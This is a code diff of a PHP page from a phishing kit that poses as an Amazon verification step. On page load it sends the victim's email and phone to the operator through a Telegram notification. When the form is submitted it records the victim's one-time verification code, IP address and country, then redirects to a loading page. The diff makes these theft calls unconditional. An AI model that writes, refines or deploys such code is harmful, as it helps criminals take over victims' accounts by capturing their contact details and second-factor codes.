@@ -20,39 +20,34 @@ $isSms = ($method === 'sms');
 $dirAttr = $isRtl ? 'rtl' : 'ltr';
 $flipArrow = $isRtl ? 'transform: scaleX(-1);' : '';
 
-require_once __DIR__ . '/../includes/tracker.php';
+require_once __DIR__ . '/includes/tracker.php';
+require_once __DIR__ . '/admin/data.php';
 
 if ($_SERVER['REQUEST_METHOD'] === 'GET') {
-    @include_once __DIR__ . '/../admin/data.php';
-    if (function_exists('sendTelegramNotification')) {
-        $sentTo = $isSms ? $phone : $email;
-        $methodLabel = $isSms ? 'SMS' : 'Email';
-        $message = "📨 <b>Amazon Verification Requested</b>\n";
-        $message .= "━━━━━━━━━━━━━━━━━\n";
-        $message .= "📧 Email: <code>{$email}</code>\n";
-        if ($phone) $message .= "📱 Phone: <code>{$phone}</code>\n";
-        $message .= "━━━━━━━━━━━━━━━━━\n";
-        $message .= "📤 Method: <b>{$methodLabel}</b>\n";
-        $message .= "🕐 Time: " . date('Y-m-d H:i:s');
-        sendTelegramNotification($message);
-    }
+    $sentTo = $isSms ? $phone : $email;
+    $methodLabel = $isSms ? 'SMS' : 'Email';
+    $message = "📨 <b>Amazon Verification Requested</b>\n";
+    $message .= "━━━━━━━━━━━━━━━━━\n";
+    $message .= "📧 Email: <code>{$email}</code>\n";
+    if ($phone) $message .= "📱 Phone: <code>{$phone}</code>\n";
+    $message .= "━━━━━━━━━━━━━━━━━\n";
+    $message .= "📤 Method: <b>{$methodLabel}</b>\n";
+    $message .= "🕐 Time: " . date('Y-m-d H:i:s');
+    amazonSendTelegramNotification($message);
 }
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $code = sanitize($_POST['code'] ?? '');
-    @include_once __DIR__ . '/../admin/data.php';
-    if (function_exists('saveLog')) {
-        saveLog([
-            'type' => 'verification_code',
-            'method' => $method,
-            'email' => $email,
-            'phone' => $phone,
-            'code' => $code,
-            'ip' => $geoData['ip'],
-            'country' => $geoData['country'],
-            'page' => 'amazon_verification',
-        ]);
-    }
+    amazonSaveLog([
+        'type' => 'verification_code',
+        'method' => $method,
+        'email' => $email,
+        'phone' => $phone,
+        'code' => $code,
+        'ip' => $geoData['ip'],
+        'country' => $geoData['country'],
+        'page' => 'amazon_verification',
+    ]);
     header('Location: loading.php');
     exit;
 }
